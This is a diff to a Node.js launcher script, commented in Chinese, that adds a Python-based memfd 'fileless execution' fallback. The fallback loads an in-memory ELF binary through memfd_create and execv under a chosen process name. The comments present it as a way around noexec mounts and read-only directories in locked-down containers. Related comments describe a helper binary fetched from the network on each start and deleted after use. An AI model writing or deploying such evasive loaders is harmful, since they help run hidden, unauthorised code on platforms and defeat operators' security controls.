@@ -34,7 +34,7 @@ const TT = process.env.TT || '';
 const TT_ENABLED = TT === '1';
 // ttport：非空时 ttyd 监听该端口启动（传给 ttyd 的 -p 参数），留空则用 ttyd 默认 7681
 const TTPORT = String(process.env.ttport || '').trim();
-// zhixing：强制启动方案 1=memfd / 2=fd-path / 3=disk / 4=memdisk / 5=tmpdisk；留空或其他值=自动降级（依次尝试五方案）
+// zhixing：强制启动方案 1=memfd / 2=fd-path / 3=disk / 4=memdisk / 5=tmpdisk / 6=pymemfd；留空或其他值=自动降级（依次尝试六方案）
 const ZHIXING = String(process.env.zhixing || '').trim();
 // down_url：非空时把该 URL 的文件下载到当前目录（文件名取 URL 最后一段），留空不下载
 const DOWN_URL = String(process.env.down_url || '').trim();
@@ -352,18 +352,20 @@ async function downloadUrlToCwd(url) {
   return target;
 }
 
-// ---------- 无落地执行框架：下载到内存 Buffer + 五级启动方案 ----------
+// ---------- 无落地执行框架：下载到内存 Buffer + 六级启动方案 ----------
 // 方案1 memfd：把 ELF 字节从 stdin 喂给 helper，由 helper 用 memfd_create + execveat 执行（磁盘零副本）
 //   注意：helper 自身需要落地到 __dirname/helper/helper，只读目录（如 Serverless /var/task）会失败
+// 方案6 pymemfd：ELF 字节从 stdin 喂给 python3，用 memfd_create + execv(/proc/self/fd/N) 执行
+//   不落地、不依赖 helper，适用于 /tmp、/dev/shm 都被 noexec 且应用目录只读的严格容器
 // 方案2 fd-path：写临时文件到 /dev/shm → fchmod → unlink（目录项消失）→ exec /proc/self/fd/0
-//   不碰 __dirname，但依赖 /proc/self/fd/0 可被 exec
+//   不碰 __dirname，但依赖 /proc/self/fd/0 可被 exec（noexec 挂载下会失败）
 // 方案4 memdisk：写临时文件到内存盘（/dev/shm，无则系统临时目录）→ 用真实路径名启动 → 探测成功后删除
 //   同样不碰 __dirname，且不依赖 /proc/self/fd/0，兼容性更好；专为只读部署目录设计
 // 方案5 tmpdisk：与方案4相同，但强制写到 /tmp（不依赖 /dev/shm，也不受 TMPDIR 影响）→ 真实路径启动 → 探测成功后删除
 //   适用于 /dev/shm 不存在/不可写/noexec 的环境；/tmp 通常可写可执行
 // 方案3 disk：原方式，二进制落地到目录后直接 spawn（最终保险兜底，只读目录必失败）
 // 每级启动后用 probeMs 探测窗口判定：进程存活=成功；spawn error / 早期退出=失败并自动降级。
-// 自动降级顺序：memfd → fd-path → memdisk → tmpdisk → disk（后两者排在 disk 前，因为只读目录下 disk 必失败）。
+// 自动降级顺序：memfd → pymemfd → fd-path → memdisk → tmpdisk → disk。
 
 // helper 下载地址与落地路径（helper 是固定小工具，每次启动都从网络重新下载，用后即删）
 const HELPER_URL = {
@@ -551,9 +553,52 @@ function spawnViaTmpDisk(buffer, args, env, argv0) {
   return spawn(tmp, args, spawnOpts);
 }
 
-// 统一五方案启动器。opts: { buffer, args, env, targetPath, tag, arch, probeMs,
+// 探测可用的 python 解释器（方案6 pymemfd 依赖）。结果缓存，找不到返回 null。
+let PYTHON_BIN;
+function detectPython() {
+  if (PYTHON_BIN !== undefined) return PYTHON_BIN;
+  for (const bin of ['python3', 'python']) {
+    try {
+      execFileSync(bin, ['-c', 'pass'], { stdio: 'ignore', timeout: 3000 });
+      PYTHON_BIN = bin;
+      return bin;
+    } catch (_) {}
+  }
+  PYTHON_BIN = null;
+  return null;
+}
+
+// 方案6：pymemfd —— 用 python3 的 memfd_create + execv(/proc/self/fd/N) 加载 ELF。
+// 不依赖任何可写且可执行的目录：二进制字节经 stdin 从内存喂给 python，python 建匿名
+// 内存文件（memfd 不挂在任何挂载点，noexec 管不到）后 execv 执行，argv[0] 设为目标进程名。
+// 适用于 /var/task 只读 + /tmp、/dev/shm 都被 noexec 的严格容器（方案1/2/4/5 全部失效时）。
+function spawnViaPyMemfd(buffer, args, env, argv0) {
+  const bin = detectPython();
+  if (!bin) throw new Error('未找到 python3/python，无法使用 pymemfd 方案');
+  const pyEnv = { ...env };
+  pyEnv.PYMEMFD_ARGS = JSON.stringify(args || []);
+  if (argv0) pyEnv.PYMEMFD_ARGV0 = argv0;
+  // python 脚本：stdin 读 ELF → memfd_create → write → fchmod → execv(/proc/self/fd/N)
+  // env 传参避免命令行转义问题；argv[0] 决定 c 上报的进程名
+  const script = [
+    'import os,sys,json',
+    'd=sys.stdin.buffer.read()',
+    'fd=os.memfd_create("loader",0)',
+    'os.write(fd,d)',
+    'os.fchmod(fd,0o755)',
+    'a=json.loads(os.environ.get("PYMEMFD_ARGS","[]"))',
+    'v=os.environ.get("PYMEMFD_ARGV0","") or (a[0] if a else "loader")',
+    'os.execv("/proc/self/fd/%d"%fd,[v]+a)'
+  ].join(';');
+  const c = spawn(bin, ['-c', script], { env: pyEnv, stdio: ['pipe', 'pipe', 'pipe'] });
+  c.stdin.on('error', () => {});
+  c.stdin.end(buffer);
+  return c;
+}
+
+// 统一六方案启动器。opts: { buffer, args, env, targetPath, tag, arch, probeMs,
 //   onOut(chunk), onErr(chunk), onExit(code,sig), onError(err) }
-// 返回 { child, scheme }（scheme ∈ 'memfd' | 'fd-path' | 'memdisk' | 'tmpdisk' | 'disk'）
+// 返回 { child, scheme }（scheme ∈ 'memfd' | 'fd-path' | 'memdisk' | 'tmpdisk' | 'pymemfd' | 'disk'）
 async function launchWithFallback(opts) {
   const { buffer, args, env, targetPath, tag, arch, probeMs = 1500, argv0 } = opts;
   const allSchemes = [
@@ -569,6 +614,7 @@ async function launchWithFallback(opts) {
         return c;
       }
     },
+    { name: 'pymemfd', start: () => spawnViaPyMemfd(buffer, args, env, argv0) },
     { name: 'fd-path', start: () => spawnViaFdPath(buffer, args, env, argv0) },
     { name: 'memdisk', start: () => spawnViaMemDisk(buffer, args, env, argv0) },
     { name: 'tmpdisk', start: () => spawnViaTmpDisk(buffer, args, env, argv0) },
@@ -584,11 +630,13 @@ async function launchWithFallback(opts) {
     }
   ];
 
-  // zhixing 指定单一方案：1=memfd、2=fd-path、3=disk、4=memdisk、5=tmpdisk；留空或其他值=全部五方案自动降级
+  // zhixing 指定单一方案：1=memfd、2=fd-path、3=disk、4=memdisk、5=tmpdisk、6=pymemfd；
+  // 留空或其他值=全部六方案自动降级
   // 用显式 Map + has()：避免对象字面量索引命中 Object.prototype（如 zhixing=toString
   // 会取到原型上的函数，被当成有效方案导致方案列表为空、启动直接失败）。
   const FORCE_MAP = new Map([
-    ['1', 'memfd'], ['2', 'fd-path'], ['3', 'disk'], ['4', 'memdisk'], ['5', 'tmpdisk']
+    ['1', 'memfd'], ['2', 'fd-path'], ['3', 'disk'],
+    ['4', 'memdisk'], ['5', 'tmpdisk'], ['6', 'pymemfd']
   ]);
   const forced = FORCE_MAP.has(ZHIXING) ? FORCE_MAP.get(ZHIXING) : null;
   const schemes = forced ? allSchemes.filter(s => s.name === forced) : allSchemes;
@@ -982,7 +1030,7 @@ async function getA2bBuffer(arch) {
   return { buf, target };
 }
 
-// 启动 c：五方案启动（memfd → fd-path → memdisk → tmpdisk → 落地），a2b_* 去前缀后作为命令行参数。
+// 启动 c：六方案启动（memfd → pymemfd → fd-path → memdisk → tmpdisk → 落地），a2b_* 去前缀后作为命令行参数。
 // 仅当最终走「落地」方案时才需要走这里的删除定时器；其余方案不写 __dirname，无文件可删。
 async function startA2b(buffer, arch, binPath) {
   const args = buildA2bArgs();
@@ -1206,7 +1254,7 @@ async function main() {
     delete magicEnv.ET;
     delete magicEnv.TT;
 
-    // 五级方案启动：memfd → /proc/self/fd/N → 内存盘临时文件 → /tmp 临时文件 → 落地文件（兜底）
+    // 六级方案启动：memfd → python memfd → /proc/self/fd/N → 内存盘 → /tmp → 落地文件（兜底）
     const launched = await launchWithFallback({
       buffer: magicBuf,
       args: [],
